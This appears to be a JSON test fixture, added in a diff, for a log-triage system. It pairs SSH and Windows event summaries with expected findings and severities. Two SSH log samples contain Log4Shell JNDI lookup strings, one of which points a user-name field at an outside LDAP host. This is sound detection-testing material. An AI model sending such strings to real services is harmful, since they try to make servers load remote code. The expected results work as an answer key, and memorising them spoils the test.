@@ -1,0 +1,179 @@
+{
+ "about": "Patterns no rule judged and attack strings in SSH (2026-12-20). my-env: a Nessus scan sends '${jndi:ldap://...nessus.org' to sshd every day from a new AWS address - a signed scan, medium; an unsigned one stays high. Its random token made every day's template new until tokens with digits were taken out. Tenant D's patch day: 30 hosts added and deleted firewall rules (4946/4948) in the minute of their Windows update (19/43/44) - lowered; two hosts that installed no update changed rules too - medium. A Linux message seen before at its usual rate, a line another rule judges (knownLines) and the update events themselves are no finding.",
+ "window": {
+  "from": "2026-12-19T03:00:00Z",
+  "to": "2026-12-20T03:00:00Z",
+  "label": "day",
+  "webSampling": 10
+ },
+ "input": {
+  "web": [],
+  "windows": [],
+  "linux": [
+   {
+    "kind": "auth_injection",
+    "host": "bastion-1",
+    "group": "ops",
+    "source": "/var/log/secure",
+    "count": "7",
+    "ips": [
+     "198.51.100.10",
+     "198.51.100.11",
+     "198.51.100.12"
+    ],
+    "accounts": [
+     null
+    ],
+    "sample": "Dec 20 02:37:02 bastion-1 sshd[4140389]: Disconnecting 198.51.100.10 port 51760: bad service request ${jndi:ldap://log4shell-ssh-37jqLdf4bL4J3VbWigAO${lower:ten}.w.nessus.org/nessus [preauth]",
+    "first": "2026-12-19T02:37:02Z",
+    "last": "2026-12-20T02:37:02Z"
+   },
+   {
+    "kind": "auth_injection",
+    "host": "app-1",
+    "group": "shop",
+    "source": "/var/log/auth.log",
+    "count": "2",
+    "ips": [
+     "203.0.113.9"
+    ],
+    "accounts": [],
+    "sample": "Dec 20 01:10:00 app-1 sshd[100]: Invalid user ${jndi:ldap://203.0.113.9:1389/a} from 203.0.113.9 port 4444",
+    "first": "2026-12-20T01:10:00Z",
+    "last": "2026-12-20T01:11:00Z"
+   }
+  ],
+  "appsec": [],
+  "patterns": [
+   {
+    "prog": "Windows Security Log",
+    "t": "4946",
+    "group": "games",
+    "now": "136",
+    "before": "11",
+    "knownLines": "0",
+    "hosts": [
+     "win-a=67",
+     "win-b=68",
+     "game-1=1"
+    ],
+    "sample": "A rule was added to the Windows Defender Firewall exception list.",
+    "first": "2026-12-19T06:00:00Z",
+    "last": "2026-12-20T02:00:00Z"
+   },
+   {
+    "prog": "Windows Security Log",
+    "t": "4947",
+    "group": "games",
+    "now": "2",
+    "before": "0",
+    "knownLines": "0",
+    "hosts": [
+     "win-a=1",
+     "win-b=1"
+    ],
+    "sample": "A change has been made to Windows Defender Firewall exception list.",
+    "first": "2026-12-19T23:00:00Z",
+    "last": "2026-12-20T02:00:00Z"
+   },
+   {
+    "prog": "Windows System Log",
+    "t": "19",
+    "group": "games",
+    "now": "4",
+    "before": "1",
+    "knownLines": "0",
+    "hosts": [
+     "win-a=2",
+     "win-b=2"
+    ],
+    "sample": "Installation Successful: Windows successfully installed the following update",
+    "first": "2026-12-19T06:00:00Z",
+    "last": "2026-12-20T02:00:00Z"
+   },
+   {
+    "prog": "Windows Security Log",
+    "t": "4625",
+    "group": "games",
+    "now": "30",
+    "before": "0",
+    "knownLines": "30",
+    "hosts": [
+     "win-a=30"
+    ],
+    "sample": "An account failed to log on.",
+    "first": "2026-12-19T06:00:00Z",
+    "last": "2026-12-20T02:00:00Z"
+   },
+   {
+    "prog": "sshd",
+    "t": "error: send_error: write: Connection reset by peer",
+    "group": null,
+    "now": "1",
+    "before": "0",
+    "knownLines": "0",
+    "hosts": [
+     "bastion-1=1"
+    ],
+    "sample": "Dec 20 01:00:00 bastion-1 sshd[1]: error: send_error: write: Connection reset by peer",
+    "first": "2026-12-20T01:00:00Z",
+    "last": "2026-12-20T01:00:00Z"
+   },
+   {
+    "prog": "sshd",
+    "t": "Connection closed by <ip> port <x>",
+    "group": null,
+    "now": "821",
+    "before": "2922",
+    "knownLines": "0",
+    "hosts": [
+     "bastion-1=821"
+    ],
+    "sample": "Dec 20 02:53:39 bastion-1 sshd[2]: Connection closed by 198.51.100.40 port 42772",
+    "first": "2026-12-19T03:51:20Z",
+    "last": "2026-12-20T02:53:39Z"
+   }
+  ]
+ },
+ "expect": [
+  {
+   "kind": "auth_injection",
+   "subject": "198.51.100.10 (3 IP)",
+   "severity": "medium",
+   "why": "a signed Nessus scan: an audit, perhaps the company's own"
+  },
+  {
+   "kind": "auth_injection",
+   "subject": "203.0.113.9",
+   "severity": "high",
+   "why": "an unsigned Log4Shell string in a user name"
+  },
+  {
+   "kind": "new_pattern",
+   "subject": "4946 방화벽 규칙 추가",
+   "severity": "medium",
+   "hosts": 1,
+   "why": "firewall rules added on a host that installed no update"
+  },
+  {
+   "kind": "new_pattern",
+   "subject": "4946 방화벽 규칙 추가 (업데이트와 함께)",
+   "severity": "low",
+   "hosts": 2,
+   "why": "the same change on the hosts that installed updates"
+  },
+  {
+   "kind": "new_pattern",
+   "subject": "4947 방화벽 규칙 변경 (업데이트와 함께)",
+   "severity": "low",
+   "hosts": 2,
+   "why": "new, but only on hosts that installed updates"
+  },
+  {
+   "kind": "new_pattern",
+   "subject": "sshd: error: send_error: write: Connection reset by peer",
+   "severity": "low"
+  }
+ ],
+ "count": 6
+}
